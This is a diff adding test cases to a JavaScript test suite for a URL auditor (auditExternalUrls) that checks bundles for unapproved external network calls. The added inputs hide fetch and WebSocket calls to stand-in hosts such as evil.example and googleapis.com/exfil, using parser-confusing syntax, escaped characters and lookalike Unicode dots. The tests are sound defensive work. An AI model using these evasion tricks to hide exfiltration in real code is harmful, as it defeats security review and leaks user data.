@@ -516,11 +516,46 @@ test('外部追蹤、未知腳本、內嵌 script、個資與 MediaPipe 記錄�
     '\u00a0--> `\nfetch(`\\x68ttps://example.net/x`);',
     '/*\n*/\u00a0--> `\nfetch(`\\x68ttps://example.net/x`);',
     '\ufeff--> `\nfetch(`\\x68ttps://example.net/x`);',
+    'async function f() { for await (const x of /`/.source) { fetch(`\\x68ttps://example.net/x`); } }',
+    'async function f() { for await (const { a } of /`/.source) { fetch(`\\x68ttps://example.net/x`); } }',
+    'export default async function() {}\n/`/\nfetch(`\\x68ttps://example.net/x`);',
+    'export default async function*() {}\n/`/\nfetch(`\\x68ttps://example.net/x`);',
+    'label: while (1) { break label\n/`/;\nfetch(`\\x68ttps://example.net/x`); }',
+    'L: for (;;) { continue L /* c */\n/`/\nfetch(`\\x68ttps://example.net/x`); }',
+    'const o = { async *m() { yield /`/; fetch(`\\x68ttps://example.net/x`); } };',
+    'class C { async *m() { yield /`/; fetch(`\\x68ttps://example.net/x`); } }',
+    'const o = { async *["m"]() { yield /`/; fetch(`\\x68ttps://example.net/x`); } };',
+    'const C = class extends (class {}) {} / 2; fetch("\\x68ttps://example.net/x"); const z = 4 / 2;',
+    'const f = function(a = function() {}) {} / 2; fetch("\\x68ttps://example.net/x"); const z = 4 / 2;',
+    'function outer() { const f = async function(a = function() {}) { await /`/; fetch(`\\x68ttps://example.net/x`); }; }',
+    'const f = function*(a = function() {}) { yield /`/; fetch(`\\x68ttps://example.net/x`); };',
+    'async function outer() { return { m() { const await = 10; const y = await / 2; fetch("\\x68ttps://example.net/x"); const z = 4 / 2; } }; }',
+    'function* outer() { return { m() { const yield = 10; const y = yield / 2; fetch("\\x68ttps://example.net/x"); const z = 4 / 2; } }; }',
+    'async function outer() { return { get x() { const await = 10; const y = await / 2; fetch("\\x68ttps://example.net/x"); const z = 4 / 2; } }; }',
+    'async\nfunction f() { const await = 10; const y = await / 2; fetch("\\x68ttps://example.net/x"); const z = 4 / 2; }',
+    'const f = async + function() { const await = 10; const y = await / 2; fetch("\\x68ttps://example.net/x"); const z = 4 / 2; };',
+    'const f = async(1) ? () => { const await = 10; const y = await / 2; fetch("\\x68ttps://example.net/x"); const z = 4 / 2; } : 0;',
+    'const f = async of => { await /`/; fetch(`\\x68ttps://example.net/x`); };',
+    'const f = async yield => { await /`/; fetch(`\\x68ttps://example.net/x`); };',
+    'const f = async async => { await /`/; fetch(`\\x68ttps://example.net/x`); };',
+    'const y = 1..return / 2; fetch("\\x68ttps://example.net/x"); const z = 4 / 2;',
+    'const { await } = o; const y = await / 2; fetch("\\x68ttps://example.net/x"); const z = 4 / 2;',
+    'let a = 1, await; const y = await / 2; fetch("\\x68ttps://example.net/x"); const z = 4 / 2;',
+    'fetch("//evil\u3002example/x")',
+    'fetch("//evil\uff0eexample/x")',
+    'fetch("//evil\uff61example/x")',
+    'fetch("http:evil\u3002example/x")',
+    'new WebSocket("wss:evil\u3002example/x")',
+    'fetch("//\u00e9vil.example/x")',
+    'fetch("http:\u00e9vil.example/x")',
+    'fetch("//a_b.example/x")',
+    'fetch("//drive.google.com@evil\u3002example/x")',
     '<!-- `\nfetch(`\\x68ttps://example.net/x`);',
   ]) {
     expect(auditExternalUrls('main.js', js, ["'self'"]).errors.length).toBeGreaterThan(0)
   }
   expect(auditExternalUrls('mediabunny.js', `fetch("${['https://github.com\x0b', 'www.googleapis.com/exfil'].join('@')}");`, ["'self'", 'https://www.googleapis.com']).errors.some(err => err.includes('第三方套件出現未核准或可連線的外部網址'))).toBe(true)
+  expect(auditExternalUrls('mediabunny.js', 'fetch("//www\u3002googleapis\u3002com/exfil");', ["'self'", 'https://www.googleapis.com']).errors.some(err => err.includes('第三方套件出現未核准或可連線的外部網址'))).toBe(true)
   expect(auditExternalUrls('vision-bundle.js', 'const f = function() {} / 2; fetch("\\x68ttps://www.googleapis.com/upload/v1/track");', ["'self'", 'https://www.googleapis.com']).errors.some(err => err.includes('未預期的外部網址'))).toBe(true)
   expect(auditExternalUrls('mediabunny.js', 'const of = 10; const y = of / 2; fetch("\\x68ttps://www.googleapis.com/exfil");', ["'self'", 'https://www.googleapis.com']).errors.some(err => err.includes('第三方套件出現未核准或可連線的外部網址'))).toBe(true)
   expect(auditExternalUrls('main.js', 'const s = "See https://drive.google.com for info"; const r = .5e-2 / 2; const p = "//foo%20bar/x";', ["'self'"]).errors).toEqual([])
